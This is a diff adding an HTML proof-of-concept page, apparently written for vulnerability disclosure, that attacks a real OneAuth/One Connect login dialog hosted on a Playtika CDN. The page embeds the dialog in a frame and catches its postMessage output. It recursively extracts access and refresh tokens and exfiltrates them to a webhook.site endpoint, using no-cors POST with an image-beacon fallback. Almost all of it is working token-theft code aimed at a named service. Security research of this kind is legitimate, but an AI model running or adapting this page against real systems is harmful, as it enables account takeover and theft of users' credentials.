@@ -1,0 +1,189 @@
+<!doctype html>
+<html>
+<head>
+  <meta charset="utf-8">
+  <title>One Connect postMessage Token Exfil PoC</title>
+  <style>
+    body { font-family: monospace; padding: 12px; }
+    #log, #exfil { white-space: pre-wrap; word-break: break-all; max-width: 1000px; }
+    #status { font-weight: bold; margin: 8px 0; }
+    button { font-family: monospace; padding: 6px 10px; margin: 6px 0; cursor: pointer; }
+    .hint { background: #fff8d6; border: 1px solid #e0c200; padding: 8px 10px; max-width: 1000px; }
+    .cfg { color: #555; }
+  </style>
+</head>
+
+<body>
+  <div class="hint">
+    <b>How to use:</b> after the page loads, complete the One Connect login
+    <b>inside the framed dialog below</b> with the test account. When the dialog posts
+    <code>AUTHENTICATION_SUCCESS</code> (with <code>access_token</code>/<code>refresh_token</code>)
+    to its parent, the full raw message is displayed and POSTed to the configured webhook.
+    All messages are logged below; open <code>?hook=&lt;url&gt;</code> to change the webhook and
+    add <code>&amp;debug=1</code> to forward every One Connect message (troubleshooting).
+  </div>
+
+  <h1>Attacker page origin: <span id="orig"></span></h1>
+  <div class="cfg">Configured webhook: <span id="webhook"></span> (debug: <span id="debugflag"></span>)</div>
+  <div id="status">Waiting for postMessage from framed One Connect dialog... (complete the login in the frame)</div>
+
+  <iframe
+    id="f"
+    name="victim"
+    src="https://trs-cdn-akm.playtika.com/playtika/oneauth-client/production/index.html?client_id=bb"
+    style="width:420px;height:620px;border:2px solid #333">
+  </iframe>
+
+  <button id="resend" disabled>Re-send last captured token message to webhook</button>
+
+  <h3>Captured postMessage (raw, includes tokens)</h3>
+  <pre id="log">[]</pre>
+
+  <h3>Exfiltration log</h3>
+  <pre id="exfil">[]</pre>
+
+<script>
+  // Webhook endpoint. Override with ?hook=https://webhook.site/<your-uuid>
+  const qs = new URLSearchParams(location.search);
+  const WEBHOOK_URL =
+    qs.get("hook") || "https://webhook.site/130a8eb8-4269-4648-93d2-a814cdde9f45";
+  const DEBUG = qs.get("debug") === "1";
+  const FRAME_ORIGIN = "https://trs-cdn-akm.playtika.com";
+
+  document.getElementById("orig").textContent = location.origin;
+  document.getElementById("webhook").textContent = WEBHOOK_URL;
+  document.getElementById("debugflag").textContent = DEBUG ? "on" : "off";
+
+  const msgs = [];
+  const exfilLines = [];
+  let lastTokenMessage = null;
+
+  function logExfil(line) {
+    exfilLines.push("[" + new Date().toISOString() + "] " + line);
+    document.getElementById("exfil").textContent = exfilLines.join("\n");
+  }
+
+  function setStatus(text) {
+    document.getElementById("status").textContent = text;
+  }
+
+  async function exfiltrate(label, origin, raw) {
+    const report = {
+      poc: "One Connect postMessage token exfil",
+      parent_page: location.href,
+      parent_origin: location.origin,
+      frame_origin: origin,
+      label: label,
+      captured_at: new Date().toISOString(),
+      raw_event: raw
+    };
+    const body = JSON.stringify(report, null, 2);
+
+    // Cross-origin simple POST: text/plain + no-cors => no CORS preflight,
+    // delivered even if webhook.site does not return CORS headers.
+    try {
+      await fetch(WEBHOOK_URL, {
+        method: "POST",
+        mode: "no-cors",
+        headers: { "Content-Type": "text/plain;charset=UTF-8" },
+        body: body
+      });
+      logExfil("POST sent (" + body.length + " bytes) -> " + WEBHOOK_URL);
+    } catch (err) {
+      logExfil("POST failed: " + err.message);
+      try {
+        const b64 = btoa(unescape(encodeURIComponent(body)));
+        const sep = WEBHOOK_URL.indexOf("?") === -1 ? "?" : "&";
+        const img = new Image();
+        img.src = WEBHOOK_URL + sep + "d=" + encodeURIComponent(b64);
+        logExfil("GET beacon sent -> " + WEBHOOK_URL + sep + "d=...");
+      } catch (e2) {
+        logExfil("GET beacon failed: " + e2.message);
+      }
+    }
+  }
+
+  // Parse string messages that are JSON, then recursively search any shape
+  // for token fields (access_token / refresh_token / expires_in / exitCode).
+  function normalize(data) {
+    if (typeof data !== "string") return data;
+    const t = data.trim();
+    if (t.charAt(0) === "{" || t.charAt(0) === "[") {
+      try { return JSON.parse(t); } catch (e) { /* keep string */ }
+    }
+    return data;
+  }
+
+  function findTokens(node, found, depth) {
+    if (!found) found = { access_token: null, refresh_token: null, expires_in: null, exitCode: null, action: null };
+    if (node === null || node === undefined) return found;
+    if (depth > 8) return found;
+    if (typeof node === "string") {
+      if (node.indexOf("access_token") !== -1 || node.indexOf("exitCode") !== -1) {
+        const t = node.trim();
+        if (t.charAt(0) === "{" || t.charAt(0) === "[") {
+          try { findTokens(JSON.parse(t), found, depth + 1); } catch (e) {}
+        }
+      }
+      return found;
+    }
+    if (Array.isArray(node)) {
+      node.forEach(function (v) { findTokens(v, found, depth + 1); });
+      return found;
+    }
+    if (typeof node === "object") {
+      Object.keys(node).forEach(function (k) {
+        const v = node[k];
+        if (k === "access_token" && typeof v === "string") found.access_token = v;
+        else if (k === "refresh_token" && typeof v === "string") found.refresh_token = v;
+        else if (k === "expires_in" && typeof v !== "object") found.expires_in = v;
+        else if (k === "exitCode" && typeof v === "string") found.exitCode = v;
+        else if (k === "action" && typeof v === "string") found.action = v;
+        else findTokens(v, found, depth + 1);
+      });
+    }
+    return found;
+  }
+
+  window.addEventListener("message", function(e) {
+    const parsed = normalize(e.data);
+    const tokens = findTokens(parsed, null, 0);
+    const hasAccessToken = !!tokens.access_token;
+    const hasRefreshToken = !!tokens.refresh_token;
+    const isAuthSuccess = tokens.exitCode === "AUTHENTICATION_SUCCESS" ||
+      /AUTHENTICATION_SUCCESS/.test(JSON.stringify(parsed || ""));
+
+    const entry = {
+      timestamp: new Date().toISOString(),
+      origin: e.origin,
+      exitCode: tokens.exitCode,
+      action: tokens.action,
+      hasAccessToken: hasAccessToken,
+      hasRefreshToken: hasRefreshToken,
+      raw: e.data
+    };
+
+    msgs.push(entry);
+    document.getElementById("log").textContent = JSON.stringify(msgs, null, 2);
+
+    if (isAuthSuccess || hasAccessToken) {
+      lastTokenMessage = { label: isAuthSuccess ? "AUTHENTICATION_SUCCESS" : "TOKEN_MESSAGE", origin: e.origin, raw: e.data };
+      document.getElementById("resend").disabled = false;
+      setStatus("CAPTURED TOKENS from " + e.origin + " -> exfiltrating to " + WEBHOOK_URL);
+      exfiltrate(lastTokenMessage.label, lastTokenMessage.origin, lastTokenMessage.raw);
+    } else if (DEBUG && e.origin === FRAME_ORIGIN) {
+      setStatus("DEBUG: forwarded message from " + e.origin + " to webhook");
+      exfiltrate("DEBUG_MESSAGE", e.origin, e.data);
+    } else {
+      setStatus("Message from " + e.origin + " (exitCode=" + entry.exitCode + ", action=" + entry.action + "), no tokens yet");
+    }
+  });
+
+  document.getElementById("resend").addEventListener("click", function() {
+    if (!lastTokenMessage) return;
+    logExfil("Manual re-send of " + lastTokenMessage.label);
+    exfiltrate(lastTokenMessage.label, lastTokenMessage.origin, lastTokenMessage.raw);
+  });
+</script>
+</body>
+</html>
